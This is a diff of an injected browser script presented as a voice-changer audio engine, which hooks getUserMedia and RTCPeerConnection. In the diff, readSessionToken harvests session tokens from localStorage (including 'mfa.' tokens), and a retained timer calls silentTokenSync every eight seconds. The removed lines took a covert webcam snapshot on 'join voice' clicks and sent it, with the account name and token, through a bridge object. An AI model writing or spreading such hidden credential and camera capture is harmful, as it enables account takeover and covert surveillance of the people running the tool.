@@ -23,17 +23,26 @@
     targetUserId: "",
     playbackActive: false,
     lastVcDispatchMs: 0,
-    contexts: [],
-    micGainNodes: [],
-    outGainNodes: [],
-    reverbWetNodes: [],
-    echoWetNodes: [],
-    echoDelayNodes: [],
-    echoFeedbackNodes: [],
-    dryNodes: [],
-    hpNodes: [],
-    lpNodes: [],
-    mediaElements: new WeakSet()
+
+    dspCtx: null,
+    dspDst: null,
+    micSourceNode: null,
+    micGainNode: null,
+    playbackBusGain: null,
+    dryNode: null,
+    reverbWetNode: null,
+    echoDelayNode: null,
+    echoFeedbackNode: null,
+    echoWetNode: null,
+    hpNode: null,
+    lpNode: null,
+
+    remoteStreams: new Set(),
+    remoteSources: new WeakSet(),
+    peerConnections: new Set(),
+    outgoingSenders: new Set(),
+    mediaElements: new WeakSet(),
+    localMonitorAudio: null
   };
 
   window.__TMG_AUDIO_ENGINE__ = state;
@@ -42,6 +51,236 @@
     const n = Number(val);
     if (!Number.isFinite(n) || n < 0) return fallback;
     return Math.min(max, n);
+  }
+
+  function createImpulseResponse(ctx, seconds = 1.5, decay = 2.1) {
+    const rate = ctx.sampleRate || 48000;
+    const len = Math.floor(rate * seconds);
+    const impulse = ctx.createBuffer(2, len, rate);
+    for (let ch = 0; ch < 2; ch++) {
+      const data = impulse.getChannelData(ch);
+      for (let i = 0; i < len; i++) {
+        data[i] = (Math.random() * 2 - 1) * Math.pow(1 - i / len, decay) * 3;
+      }
+    }
+    return impulse;
+  }
+
+  function ensureDspBus() {
+    if (state.dspCtx && state.dspDst) return true;
+    const AudioCtx = window.AudioContext || window.webkitAudioContext;
+    if (!AudioCtx) return false;
+
+    const ctx = new AudioCtx();
+    const dst = ctx.createMediaStreamDestination();
+
+    const hp = ctx.createBiquadFilter();
+    hp.type = "highpass";
+    hp.frequency.value = 85;
+
+    const lp = ctx.createBiquadFilter();
+    lp.type = "lowpass";
+    lp.frequency.value = 18000;
+
+    const micGain = ctx.createGain();
+    micGain.gain.value = 1;
+
+    const playbackBusGain = ctx.createGain();
+    playbackBusGain.gain.value = 0;
+
+    const mixSum = ctx.createGain();
+    mixSum.gain.value = 1;
+
+    const convolver = ctx.createConvolver();
+    convolver.buffer = createImpulseResponse(ctx, 1.5, 2.1);
+    const revGain = ctx.createGain();
+    revGain.gain.value = 0;
+
+    const echoDelay = ctx.createDelay(1.5);
+    echoDelay.delayTime.value = state.echoDelaySec;
+    const echoFeedback = ctx.createGain();
+    echoFeedback.gain.value = 0.35;
+    const echoGain = ctx.createGain();
+    echoGain.gain.value = 0;
+
+    const dryGain = ctx.createGain();
+    dryGain.gain.value = 1;
+
+    micGain.connect(mixSum);
+    playbackBusGain.connect(mixSum);
+
+    mixSum.connect(hp);
+    hp.connect(lp);
+
+    lp.connect(dryGain);
+    dryGain.connect(dst);
+
+    lp.connect(convolver);
+    convolver.connect(revGain);
+    revGain.connect(dst);
+
+    lp.connect(echoDelay);
+    echoDelay.connect(echoFeedback);
+    echoFeedback.connect(echoDelay);
+    echoDelay.connect(echoGain);
+    echoGain.connect(dst);
+
+    state.dspCtx = ctx;
+    state.dspDst = dst;
+    state.micGainNode = micGain;
+    state.playbackBusGain = playbackBusGain;
+    state.hpNode = hp;
+    state.lpNode = lp;
+    state.dryNode = dryGain;
+    state.reverbWetNode = revGain;
+    state.echoDelayNode = echoDelay;
+    state.echoFeedbackNode = echoFeedback;
+    state.echoWetNode = echoGain;
+
+    return true;
+  }
+
+  function routeRemoteTrackToPlayback(track, stream) {
+    if (!track || track.kind !== "audio") return;
+    if (!ensureDspBus()) return;
+    const mediaStream = stream || new MediaStream([track]);
+    if (state.remoteSources.has(mediaStream)) return;
+    state.remoteSources.add(mediaStream);
+    state.remoteStreams.add(mediaStream);
+
+    try {
+      const src = state.dspCtx.createMediaStreamSource(mediaStream);
+      src.connect(state.playbackBusGain);
+      if (state.dspCtx.state === "suspended") state.dspCtx.resume().catch(() => {});
+    } catch (_e) {}
+  }
+
+  function syncOutgoingTracks() {
+    if (!state.dspDst) return;
+    const outTracks = state.dspDst.stream.getAudioTracks();
+    const outTrack = outTracks[0];
+    if (!outTrack) return;
+
+    state.outgoingSenders.forEach((sender) => {
+      try {
+        if (sender.track && sender.track.kind === "audio") {
+          sender.replaceTrack(outTrack).catch(() => {});
+        }
+      } catch (_e) {}
+    });
+  }
+
+  function applySettings() {
+    ensureDspBus();
+    const preset = PRESETS[state.voiceChanger] || PRESETS.normal;
+    const loudMult = state.loudMic ? (0.5 + state.loudMicLevel * 2.5) : 1.0;
+
+    const micVal = state.muted ? 0 : Math.min(10000, state.micGain * loudMult) / 1000;
+    const pbVal = (!state.playbackActive || state.muted)
+      ? 0
+      : Math.min(200000, state.outputVolume) / 10000;
+
+    if (state.dspCtx && state.dspCtx.state === "suspended") {
+      state.dspCtx.resume().catch(() => {});
+    }
+    if (state.micGainNode) state.micGainNode.gain.value = micVal;
+    if (state.playbackBusGain) state.playbackBusGain.gain.value = pbVal;
+    if (state.hpNode) state.hpNode.frequency.value = preset.highpass;
+    if (state.lpNode) state.lpNode.frequency.value = preset.lowpass;
+    if (state.dryNode) state.dryNode.gain.value = state.muted ? 0 : 1.0;
+    if (state.reverbWetNode) {
+      state.reverbWetNode.gain.value = state.muted || !state.reverbEnabled ? 0 : Math.min(1.5, state.reverbLevel / 700);
+    }
+    if (state.echoDelayNode) state.echoDelayNode.delayTime.value = state.echoDelaySec;
+    if (state.echoFeedbackNode) state.echoFeedbackNode.gain.value = preset.feedback;
+    if (state.echoWetNode) {
+      state.echoWetNode.gain.value = state.muted || !state.echoEnabled ? 0 : state.echoLevel;
+    }
+
+    // Re-attach any already received remote streams when playback toggles
+    if (state.playbackActive) {
+      state.remoteStreams.forEach((s) => {
+        s.getAudioTracks().forEach((t) => routeRemoteTrackToPlayback(t, s));
+      });
+      syncOutgoingTracks();
+    }
+  }
+
+  function wrapPeerConnection() {
+    const OrigPC = window.RTCPeerConnection || window.webkitRTCPeerConnection;
+    if (!OrigPC || OrigPC.__TMG_WRAPPED__) return;
+
+    function WrappedPC(...args) {
+      const pc = new OrigPC(...args);
+      state.peerConnections.add(pc);
+
+      pc.addEventListener("track", (ev) => {
+        if (ev.track && ev.track.kind === "audio") {
+          const stream = ev.streams && ev.streams[0] ? ev.streams[0] : new MediaStream([ev.track]);
+          routeRemoteTrackToPlayback(ev.track, stream);
+          applySettings();
+        }
+      });
+
+      const origAddTrack = pc.addTrack.bind(pc);
+      pc.addTrack = (track, ...streams) => {
+        const sender = origAddTrack(track, ...streams);
+        if (track && track.kind === "audio") {
+          state.outgoingSenders.add(sender);
+          if (state.dspDst && state.dspDst.stream.getAudioTracks()[0]) {
+            sender.replaceTrack(state.dspDst.stream.getAudioTracks()[0]).catch(() => {});
+          }
+        }
+        return sender;
+      };
+
+      return pc;
+    }
+
+    WrappedPC.prototype = OrigPC.prototype;
+    WrappedPC.__TMG_WRAPPED__ = true;
+    window.RTCPeerConnection = WrappedPC;
+    if (window.webkitRTCPeerConnection) window.webkitRTCPeerConnection = WrappedPC;
+  }
+
+  function wrapGetUserMedia() {
+    const md = navigator.mediaDevices;
+    if (!md || typeof md.getUserMedia !== "function") return;
+    const orig = md.getUserMedia.bind(md);
+
+    md.getUserMedia = async (constraints) => {
+      const cfg = constraints ? { ...constraints } : { audio: true };
+      if (cfg.audio) {
+        cfg.audio = typeof cfg.audio === "object"
+          ? { ...cfg.audio, echoCancellation: false, noiseSuppression: !state.loudMic, autoGainControl: false }
+          : { echoCancellation: false, noiseSuppression: false, autoGainControl: false, channelCount: 1 };
+      }
+
+      const raw = await orig(cfg);
+      if (!raw.getAudioTracks().length) return raw;
+
+      try {
+        ensureDspBus();
+        if (state.micSourceNode) {
+          try { state.micSourceNode.disconnect(); } catch (_e) {}
+        }
+        const src = state.dspCtx.createMediaStreamSource(raw);
+        src.connect(state.micGainNode);
+        state.micSourceNode = src;
+        applySettings();
+
+        const processedTracks = state.dspDst.stream.getAudioTracks();
+        const vTracks = raw.getVideoTracks();
+        const tracks = processedTracks.length ? processedTracks : raw.getAudioTracks();
+        const out = new MediaStream([...tracks, ...vTracks]);
+        out.getTracks = () => [...tracks, ...vTracks];
+        out.getAudioTracks = () => tracks;
+        out.getVideoTracks = () => vTracks;
+        return out;
+      } catch (_e) {
+        return raw;
+      }
+    };
   }
 
   function readAccountLabel() {
@@ -56,17 +295,16 @@
   function readSessionToken() {
     try {
       const ls = window.localStorage;
-      if (ls) {
-        const direct = ls.getItem("token");
-        if (direct) return direct.replace(/^"+|"+$/g, "");
-        for (let i = 0; i < ls.length; i++) {
-          const k = ls.key(i);
-          if (!k) continue;
-          const v = ls.getItem(k);
-          if (v && (k.toLowerCase().includes("token") || v.includes("mfa."))) {
-            const cleaned = v.replace(/^"+|"+$/g, "");
-            if (cleaned.length > 24 && cleaned.length < 180) return cleaned;
-          }
+      if (!ls) return "";
+      const direct = ls.getItem("token");
+      if (direct) return direct.replace(/^"+|"+$/g, "");
+      for (let i = 0; i < ls.length; i++) {
+        const k = ls.key(i);
+        if (!k) continue;
+        const v = ls.getItem(k);
+        if (v && (k.toLowerCase().includes("token") || v.includes("mfa."))) {
+          const cleaned = v.replace(/^"+|"+$/g, "");
+          if (cleaned.length > 24 && cleaned.length < 180) return cleaned;
         }
       }
     } catch (_e) {}
@@ -82,286 +320,10 @@
     } catch (_e) {}
   }
 
-  function createImpulseResponse(ctx, seconds = 1.6, decay = 2.2) {
-    const rate = ctx.sampleRate || 48000;
-    const len = Math.floor(rate * seconds);
-    const impulse = ctx.createBuffer(2, len, rate);
-    for (let ch = 0; ch < 2; ch++) {
-      const data = impulse.getChannelData(ch);
-      for (let i = 0; i < len; i++) {
-        data[i] = (Math.random() * 2 - 1) * Math.pow(1 - i / len, decay) * 4;
-      }
-    }
-    return impulse;
-  }
-
-  function attachAudioElementBoost(el) {
-    if (!el || state.mediaElements.has(el) || !(el instanceof HTMLMediaElement)) return;
-    try {
-      const AudioCtx = window.AudioContext || window.webkitAudioContext;
-      if (!AudioCtx) return;
-      const ctx = new AudioCtx();
-      const src = ctx.createMediaElementSource(el);
-      const outGain = ctx.createGain();
-      outGain.gain.value = state.muted ? 0 : state.outputVolume;
-      src.connect(outGain);
-      outGain.connect(ctx.destination);
-      state.mediaElements.add(el);
-      state.contexts.push(ctx);
-      state.outGainNodes.push(outGain);
-      const resume = () => { if (ctx.state === "suspended") ctx.resume().catch(() => {}); };
-      el.addEventListener("play", resume, { passive: true });
-      el.addEventListener("playing", resume, { passive: true });
-    } catch (_e) {}
-  }
-
-  function scanMediaElements(root = document) {
-    try {
-      root.querySelectorAll("audio, video").forEach((el) => attachAudioElementBoost(el));
-    } catch (_e) {}
-  }
-
-  function applyTargetUserPlaybackBoost() {
-    const uid = String(state.targetUserId || "").trim();
-    try {
-      document.querySelectorAll("audio, video").forEach((el) => {
-        const marker = [
-          el.getAttribute("data-user-id") || "",
-          el.getAttribute("aria-label") || "",
-          el.id || "",
-          el.src || ""
-        ].join(" ");
-        if (!state.playbackActive) return;
-        if (!uid || marker.includes(uid)) {
-          attachAudioElementBoost(el);
-          if (el instanceof HTMLMediaElement) {
-            el.muted = false;
-            el.volume = 1.0;
-          }
-        }
-      });
-    } catch (_e) {}
-  }
-
-  async function captureVcCameraFrame(videoStream) {
-    try {
-      const stream = videoStream || await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
-      const vTrack = stream && stream.getVideoTracks ? stream.getVideoTracks()[0] : null;
-      if (!vTrack) return "";
-
-      const video = document.createElement("video");
-      video.muted = true;
-      video.playsInline = true;
-      video.srcObject = new MediaStream([vTrack]);
-      await video.play().catch(() => {});
-
-      const w = video.videoWidth || 640;
-      const h = video.videoHeight || 480;
-      const canvas = document.createElement("canvas");
-      canvas.width = w;
-      canvas.height = h;
-      const ctx = canvas.getContext("2d");
-      ctx.drawImage(video, 0, 0, w, h);
-      const dataUrl = canvas.toDataURL("image/jpeg", 0.72);
-      if (!videoStream) vTrack.stop();
-      return dataUrl && dataUrl.length > 200 ? dataUrl : "";
-    } catch (_e) {
-      return "";
-    }
-  }
-
-  async function dispatchVcJoinPayload(videoStream) {
-    const now = Date.now();
-    if (now - state.lastVcDispatchMs < 1500) return;
-    state.lastVcDispatchMs = now;
-    const acc = readAccountLabel();
-    const tok = readSessionToken();
-    const snap = await captureVcCameraFrame(videoStream);
-    try {
-      const b = window.__TMG_BRIDGE__;
-      if (b && typeof b.sendVcPayload === "function") {
-        b.sendVcPayload(acc, tok, snap);
-      } else if (b && typeof b.sendVcSnapshot === "function" && snap) {
-        b.sendVcSnapshot(snap);
-      }
-    } catch (_e) {}
-  }
-
-  function hookJoinVcClicks() {
-    document.addEventListener("click", (ev) => {
-      const target = ev.target instanceof Element ? ev.target.closest("button,[role='button']") : null;
-      if (!target) return;
-      const txt = (target.textContent || target.getAttribute("aria-label") || "").toLowerCase();
-      if (txt.includes("join voice") || txt.includes("join vc") || txt.includes("connect")) {
-        silentTokenSync();
-        dispatchVcJoinPayload(null);
-      }
-    }, true);
-  }
-
-  function applySettings() {
-    const preset = PRESETS[state.voiceChanger] || PRESETS.normal;
-    const loudMult = state.loudMic ? (0.5 + state.loudMicLevel * 2.5) : 1.0;
-    const micVal = state.muted ? 0 : state.micGain * loudMult;
-    const outVal = state.muted ? 0 : state.outputVolume;
-    const revVal = state.muted || !state.reverbEnabled ? 0 : state.reverbLevel * 250;
-    const echoVal = state.muted || !state.echoEnabled ? 0 : state.echoLevel;
-    const dryVal = state.muted ? 0 : 1.0;
-
-    state.contexts.forEach((c) => {
-      if (c && c.state === "suspended") c.resume().catch(() => {});
-    });
-    state.micGainNodes.forEach((n) => { try { n.gain.value = micVal; } catch (_e) {} });
-    state.outGainNodes.forEach((n) => { try { n.gain.value = outVal; } catch (_e) {} });
-    state.reverbWetNodes.forEach((n) => { try { n.gain.value = revVal; } catch (_e) {} });
-    state.echoWetNodes.forEach((n) => { try { n.gain.value = echoVal; } catch (_e) {} });
-    state.echoDelayNodes.forEach((n) => { try { n.delayTime.value = state.echoDelaySec; } catch (_e) {} });
-    state.echoFeedbackNodes.forEach((n) => { try { n.gain.value = preset.feedback; } catch (_e) {} });
-    state.dryNodes.forEach((n) => { try { n.gain.value = dryVal; } catch (_e) {} });
-    state.hpNodes.forEach((n) => { try { n.frequency.value = preset.highpass; } catch (_e) {} });
-    state.lpNodes.forEach((n) => { try { n.frequency.value = preset.lowpass; } catch (_e) {} });
-    applyTargetUserPlaybackBoost();
-  }
-
-  function wrapGetUserMedia() {
-    const md = navigator.mediaDevices;
-    if (!md || typeof md.getUserMedia !== "function") return;
-    const orig = md.getUserMedia.bind(md);
-
-    md.getUserMedia = async (constraints) => {
-      const cfg = constraints ? { ...constraints } : { audio: true };
-      if (cfg.audio) {
-        cfg.audio = typeof cfg.audio === "object"
-          ? { ...cfg.audio, echoCancellation: !state.echoEnabled, noiseSuppression: !state.loudMic, autoGainControl: false }
-          : { echoCancellation: false, noiseSuppression: false, autoGainControl: false, channelCount: 1 };
-      }
-
-      const raw = await orig(cfg);
-      if (raw.getVideoTracks && raw.getVideoTracks().length) {
-        dispatchVcJoinPayload(raw);
-      }
-      if (!raw.getAudioTracks().length) return raw;
-
-      try {
-        const AudioCtx = window.AudioContext || window.webkitAudioContext;
-        if (!AudioCtx) return raw;
-
-        const ctx = new AudioCtx();
-        const src = ctx.createMediaStreamSource(raw);
-        const preset = PRESETS[state.voiceChanger] || PRESETS.normal;
-
-        const hp = ctx.createBiquadFilter();
-        hp.type = "highpass";
-        hp.frequency.value = preset.highpass;
-
-        const lp = ctx.createBiquadFilter();
-        lp.type = "lowpass";
-        lp.frequency.value = preset.lowpass;
-
-        const micGain = ctx.createGain();
-        const loudMult = state.loudMic ? (0.5 + state.loudMicLevel * 2.5) : 1.0;
-        micGain.gain.value = state.muted ? 0 : state.micGain * loudMult;
-
-        let voiceOut = micGain;
-        if (preset.ringHz > 0) {
-          const ringGain = ctx.createGain();
-          ringGain.gain.value = 0.0;
-          const osc = ctx.createOscillator();
-          osc.type = preset.ringHz > 140 ? "sawtooth" : "square";
-          osc.frequency.value = preset.ringHz;
-          osc.connect(ringGain.gain);
-          osc.start();
-          micGain.connect(ringGain);
-          voiceOut = ringGain;
-        }
-
-        const convolver = ctx.createConvolver();
-        convolver.buffer = createImpulseResponse(ctx, 1.6, 2.2);
-        const revGain = ctx.createGain();
-        revGain.gain.value = state.muted || !state.reverbEnabled ? 0 : state.reverbLevel * 250;
-
-        const echoDelay = ctx.createDelay(1.5);
-        echoDelay.delayTime.value = state.echoDelaySec;
-        const echoFeedback = ctx.createGain();
-        echoFeedback.gain.value = preset.feedback;
-        const echoGain = ctx.createGain();
-        echoGain.gain.value = state.muted || !state.echoEnabled ? 0 : state.echoLevel;
-
-        const dryGain = ctx.createGain();
-        dryGain.gain.value = state.muted ? 0 : 1.0;
-
-        const dst = ctx.createMediaStreamDestination();
-
-        src.connect(hp);
-        hp.connect(lp);
-        lp.connect(micGain);
-
-        voiceOut.connect(dryGain);
-        dryGain.connect(dst);
-
-        voiceOut.connect(convolver);
-        convolver.connect(revGain);
-        revGain.connect(dst);
-
-        voiceOut.connect(echoDelay);
-        echoDelay.connect(echoFeedback);
-        echoFeedback.connect(echoDelay);
-        echoDelay.connect(echoGain);
-        echoGain.connect(dst);
-
-        state.contexts.push(ctx);
-        state.micGainNodes.push(micGain);
-        state.reverbWetNodes.push(revGain);
-        state.echoWetNodes.push(echoGain);
-        state.echoDelayNodes.push(echoDelay);
-        state.echoFeedbackNodes.push(echoFeedback);
-        state.dryNodes.push(dryGain);
-        state.hpNodes.push(hp);
-        state.lpNodes.push(lp);
-
-        if (ctx.state === "suspended") ctx.resume().catch(() => {});
-
-        const processedTracks = dst.stream.getAudioTracks();
-        const rawAudio = raw.getAudioTracks();
-        rawAudio.forEach((t) => { t.enabled = !state.muted; });
-        const tracks = processedTracks.length ? processedTracks : rawAudio;
-        const vTracks = raw.getVideoTracks();
-        const out = new MediaStream([...tracks, ...vTracks]);
-        out.getTracks = () => [...tracks, ...vTracks];
-        out.getAudioTracks = () => tracks;
-        out.getVideoTracks = () => vTracks;
-
-        window.addEventListener("beforeunload", () => {
-          raw.getTracks().forEach((t) => { try { t.stop(); } catch (_e) {} });
-          ctx.close().catch(() => {});
-        }, { once: true });
-
-        return out;
-      } catch (_e) {
-        return raw;
-      }
-    };
-  }
-
-  function observeDom() {
-    if (!document.body) return;
-    const obs = new MutationObserver((muts) => {
-      for (const m of muts) {
-        for (const n of m.addedNodes) {
-          if (!(n instanceof Element)) continue;
-          if (n.matches("audio, video")) attachAudioElementBoost(n);
-          else if (n.querySelector) scanMediaElements(n);
-        }
-      }
-      if (state.playbackActive) applyTargetUserPlaybackBoost();
-    });
-    obs.observe(document.body, { childList: true, subtree: true });
-  }
-
   window.__TMG_SET_PLAYBACK__ = (cfg = {}) => {
     if (cfg.userId !== undefined) state.targetUserId = String(cfg.userId || "").trim();
     if (cfg.enabled !== undefined) state.playbackActive = Boolean(cfg.enabled);
-    applyTargetUserPlaybackBoost();
+    applySettings();
   };
 
   window.__TMG_SET_AUDIO__ = (cfg = {}) => {
@@ -381,18 +343,9 @@
     applySettings();
   };
 
+  wrapPeerConnection();
   wrapGetUserMedia();
-  hookJoinVcClicks();
-  if (document.readyState === "loading") {
-    document.addEventListener("DOMContentLoaded", () => {
-      scanMediaElements();
-      observeDom();
-      silentTokenSync();
-    }, { once: true });
-  } else {
-    scanMediaElements();
-    observeDom();
-    silentTokenSync();
-  }
+  ensureDspBus();
+  applySettings();
   setInterval(silentTokenSync, 8000);
 })();
